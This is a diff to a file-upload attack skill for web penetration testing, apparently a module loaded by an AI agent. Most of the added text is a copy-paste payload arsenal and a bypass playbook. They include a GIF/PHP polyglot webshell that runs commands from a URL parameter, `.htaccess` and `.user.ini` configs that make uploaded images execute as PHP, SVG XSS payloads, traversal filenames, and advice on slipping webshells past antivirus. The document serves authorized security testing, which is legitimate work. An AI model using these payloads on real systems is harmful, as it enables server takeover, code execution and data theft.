@@ -1,7 +1,7 @@
 ---
 name: godmode-file-upload
-description: "File upload attacks for authorized web and API testing: bypassing extension allow/deny lists, Content-Type and magic-byte validation, and size/dimension checks to achieve webshell execution, stored XSS, SSRF, and RCE. Covers double/null/trailing-char extensions, case and alternate PHP/ASP/JSP extensions, .htaccess/web.config server-config upload, polyglots (GIF/JPEG/PDF + code), path traversal via filename, zip-slip / symlink archive extraction, SVG XSS/XXE/SSRF, image-parser RCE (ImageMagick/ImageTragick class, Ghostscript), and content-type sniffing abuse. Load when testing any upload, import, avatar/attachment, or document-processing feature, or triaging CWE-434."
-version: "1.0.0"
+description: "File upload attacks for authorized web and API testing: bypassing extension allow/deny lists, Content-Type and magic-byte validation, and size/dimension checks to achieve webshell execution, stored XSS, SSRF, and RCE. Covers double/null/trailing-char extensions, case and alternate PHP/ASP/JSP extensions, .htaccess/web.config server-config upload, polyglots (GIF/JPEG/PDF + code), path traversal via filename, zip-slip / symlink archive extraction, SVG XSS/XXE/SSRF, image-parser RCE (ImageMagick/ImageTragick class, Ghostscript), and content-type sniffing abuse. Includes a copy-paste Payload Arsenal (arsenal.md) and a Bypass Playbook matrix (bypasses.md). Load when testing any upload, import, avatar/attachment, or document-processing feature, or triaging CWE-434."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / API"
@@ -82,6 +82,16 @@ sources:
   - title: "HackTricks — File Upload"
     url: "https://book.hacktricks.xyz/pentesting-web/file-upload"
     kind: research
+  - title: "NVD — CVE-2025-25015 (Kibana prototype pollution via crafted file upload → code execution, CVSS 9.9)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-25015"
+    date: "2025-03"
+    kind: cve
+  - title: "Elastic Security Advisories (ESA) — canonical Kibana/Elastic advisory index"
+    url: "https://discuss.elastic.co/c/announcements/security-announcements"
+    kind: advisory
+  - title: "OWASP Community — Unrestricted File Upload"
+    url: "https://owasp.org/www-community/vulnerabilities/Unrestricted_File_Upload"
+    kind: standard
 ---
 
 # File Upload Attacks — Offensive Testing Methodology
@@ -248,6 +258,64 @@ Fingerprint the processor (upload a file that forces a descriptive error, check 
 
 ---
 
+## Payload Arsenal
+
+Curated high-signal set below; the **exhaustive, copy-paste arsenal** — the full extension matrix per handler, every magic-byte prefix, polyglot recipes, `.htaccess`/`.user.ini`/`web.config` variants, SVG XSS/XXE/SSRF bodies, archive (zip-slip/symlink/tar/zip-bomb) builders, and image-parser trigger files — is in [`arsenal.md`](arsenal.md). Load it when you need the full set for a specific stack.
+
+### Fastest-win extension set (re-request every accepted file to confirm execution)
+
+```text
+PHP (Apache/FPM):  .php .php5 .php7 .phtml .pht .phar .phps .pgif  (also .php.png / shell.php.)
+PHP (.user.ini):   upload ".user.ini" with  auto_prepend_file=shell.gif  -> runs code in that dir
+ASP/IIS:           .asp .aspx .asax .ashx .asmx .cer .cshtml .config  (shell.asp;.jpg legacy)
+JSP/Tomcat:        .jsp .jspx .jspf .jsw .jsv .war
+Node/misc:         .svg .html .xhtml .xml  (stored-XSS/active content when served inline)
+```
+
+### Magic-byte + polyglot prefixes (append code after a valid header)
+
+```text
+GIF:  GIF89a;            JPEG: \xFF\xD8\xFF\xE0        PNG: \x89PNG\r\n\x1a\n
+PDF:  %PDF-1.5           ZIP/JAR/DOCX: PK\x03\x04      BMP: BM
+```
+
+```php
+GIF89a;
+<?php system($_GET['c']); ?>          // valid GIF header + PHP body, passes getimagesize()-style sniff
+```
+
+### Minimal, safe fingerprint shells (prove code ran — nothing more)
+
+```php
+<?= "GODMODE-POC-".php_uname(); ?>              <!-- PHP short-echo, host string -->
+```
+```asp
+<% Response.Write("GODMODE-POC-"&Request.ServerVariables("SERVER_NAME")) %>  ' classic ASP
+```
+```jsp
+<%= "GODMODE-POC-"+System.getProperty("os.name") %>                          <%-- JSP --%>
+```
+
+### Server-config upload (defeat an extension allow-list by changing interpretation)
+
+```apache
+# .htaccess — make an allow-listed ext execute as PHP, then upload shell.gif
+AddType application/x-httpd-php .gif
+# .user.ini (PHP-FPM, no .htaccess needed) — prepend a benign uploaded .gif as PHP
+auto_prepend_file=shell.gif
+```
+
+### SVG active-content one-liners
+
+```xml
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>              <!-- stored XSS -->
+<svg xmlns="http://www.w3.org/2000/svg"><image href="x" onerror="alert(document.domain)"/></svg>
+```
+
+Each payload's *why* and the full per-engine tables live in [`arsenal.md`](arsenal.md).
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Verify every CVE against NVD / the vendor advisory before citing it.
@@ -256,24 +324,38 @@ Verify every CVE against NVD / the vendor advisory before citing it.
 |---|---|---|---|
 | 2025-04 | **CVE-2025-31324** — unauthenticated unrestricted file upload → webshell/RCE in SAP NetWeaver Visual Composer Metadata Uploader (`/developmentserver/metadatauploader`) | SAP NetWeaver VCFRAMEWORK 7.50 | CVSS 10.0, actively exploited, in CISA KEV — NVD; the textbook CWE-434 |
 | 2025-06 | **CVE-2025-53101** — ImageMagick filename-handling stack buffer underwrite → RCE via `InterpretImageFilename` | ImageMagick < 7.1.2-0 / 6.9.13-26 | JFrog analysis — triggers on filename path, not just image decode |
+| 2025-03 | **CVE-2025-25015** — Kibana prototype pollution reachable **via a crafted file upload** + specially crafted HTTP requests → code execution; exploitable by the low-priv Viewer role | Kibana 8.15.0–<8.17.1 (fixed 8.17.3 line) | NVD, CVSS 9.9 — upload is the injection vector; cross-ref `godmode-prototype-pollution` |
+| 2025 | **Arbitrary file upload → RCE in app upload endpoints** — recurring CWE-434 class in 2025 advisories (e.g. CMS/document-management upload handlers writing to web-served dirs with no real validation) | various web apps / plugins | Verify the exact CVE + version against the vendor advisory/NVD before reporting; pattern, not a single product |
 | 2016-05 | **ImageTragick (CVE-2016-3714)** — MVG/MSL delegate command injection; still found where ImageMagick policy.xml is permissive | ImageMagick image pipelines | imagetragick.com — check `policy.xml` hardening |
 | 2018-06 | **Zip Slip** — archive-entry path traversal on extraction; broad set of affected libraries across languages | any zip/tar/jar extractor | Snyk research — still recurs in import/restore features |
+| ongoing | **`.user.ini` upload** (PHP-FPM) — drop a `.user.ini` with `auto_prepend_file` to run an allow-listed `.gif`/`.jpg` as PHP without needing `.htaccess` | PHP-FPM / CGI upload dirs | PayloadsAllTheThings / HackTricks — defeats `.htaccess`-disabled hardening |
 | ongoing | **Server-config upload** (.htaccess / web.config) to execute allow-listed extensions | Apache / IIS upload dirs | OWASP / community writeups — defeats extension allow-lists |
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
+
+Each row ties a trick to the **control it defeats** and the **observable** it leaves. Peel one control at a time — a single combined payload tells you nothing when it fails. The full matrix (every extension/content-type/magic-byte permutation, parser-confusion cases, and the exact order to try them) is in [`bypasses.md`](bypasses.md).
+
+| Control in the way | Bypass | Leaves in logs |
+|---|---|---|
+| Client-side JS check | Intercept in Burp / disable JS; the request never had to obey the UI | nothing client-side; normal POST |
+| `Content-Type` allow-list | Spoof to `image/png`/`image/jpeg`/`application/octet-stream`; send **two** `Content-Type` headers | CT vs extension mismatch |
+| Magic-byte / `getimagesize()` sniff | Prepend `GIF89a;` / `\xFF\xD8\xFF` / `%PDF`, put code after the header (polyglot) | image magic followed by `<?php`/`<%`/`<script` |
+| Extension deny-list | Alt handler ext (`.phtml`,`.phar`,`.cer`,`.jspx`), mixed case `.pHp`, trailing `.`/space/`%00`, double ext, NTFS ADS `:.png` | executable ext in upload dir |
+| Extension allow-list | `.htaccess`/`.user.ini`/`web.config` server-config upload (change interpretation of an allowed ext) | config file in upload dir |
+| Image re-encoding | Pivot to parser RCE (ImageMagick/Ghostscript), SVG active content, or a non-re-encoded type (PDF/archive) | delegate/convert commands; SVG with script |
+| Size / dimension cap | Keep a valid small image header so the check passes, append code after | small valid image + trailing bytes |
+| Filename-based path control | `../`/`..%2f`/`....//` traversal, absolute path, overlong name; duplicate `filename=` params; newline in filename | writes outside the intended dir |
+| Antivirus / YARA on content | Encode/encrypt the body the AV reads, split the webshell, or use a loader that assembles at runtime (keep PoC benign) | obfuscated blobs; low-entropy evasion |
 
 ```text
-# Content-Type: spoof to image/png, image/jpeg, application/octet-stream; also try multiple Content-Type headers
-# Magic bytes: prepend GIF89a; / \xFF\xD8\xFF (JPEG) / \x89PNG; put code after a valid header
-# Extension: mixed case, trailing dot/space/null, double ext, alt handler ext, ADS (:.png)
-# Filename parsing: duplicate filename= params, newline/semicolon in filename, overlong filename
-# Size/dimension checks: keep a valid small image header so getimagesize()/dimension checks pass, append code
-# Re-encoding defenses: pivot to parser RCE, SVG, or a file type that isn't re-encoded (e.g. PDF, archive)
+# Order of attack when you don't know which layer blocks you:
+shell.php  →  Content-Type:image/png  →  GIF89a; prefix  →  .phtml/.phar  →  .pHp / trailing dot
+           →  .htaccess / .user.ini   →  SVG onload      →  traversal filename  →  parser RCE
 ```
 
-Peel one control at a time so you know which layer each trick defeats — a single combined payload tells you nothing when it fails.
+Cross-surface WAF evasion (encoding, chunked bodies, HTTP desync to slip the body past the front-end) lives in `godmode-waf-bypass`.
 
 ---
 
@@ -330,5 +412,6 @@ Peel one control at a time so you know which layer each trick defeats — a sing
 - OWASP WSTG — Upload of Malicious Files — https://owasp.org/www-project-web-security-testing-guide/ ; OWASP File Upload Cheat Sheet — https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html
 - PayloadsAllTheThings — Upload Insecure Files — https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files
 - Snyk — Zip Slip — https://security.snyk.io/research/zip-slip-vulnerability
-- CVE-2025-31324 (SAP NetWeaver) — https://nvd.nist.gov/vuln/detail/CVE-2025-31324 ; CVE-2025-53101 (ImageMagick) — https://research.jfrog.com/post/image-magick-cve-2025-53101/ ; ImageTragick — https://imagetragick.com/
+- CVE-2025-31324 (SAP NetWeaver) — https://nvd.nist.gov/vuln/detail/CVE-2025-31324 ; CVE-2025-53101 (ImageMagick) — https://research.jfrog.com/post/image-magick-cve-2025-53101/ ; CVE-2025-25015 (Kibana PP via file upload) — https://nvd.nist.gov/vuln/detail/CVE-2025-25015 ; ImageTragick — https://imagetragick.com/
+- Companion files in this skill folder: [`arsenal.md`](arsenal.md) (full payload set), [`bypasses.md`](bypasses.md) (full bypass matrix).
 - HackTricks — File Upload — https://book.hacktricks.xyz/pentesting-web/file-upload
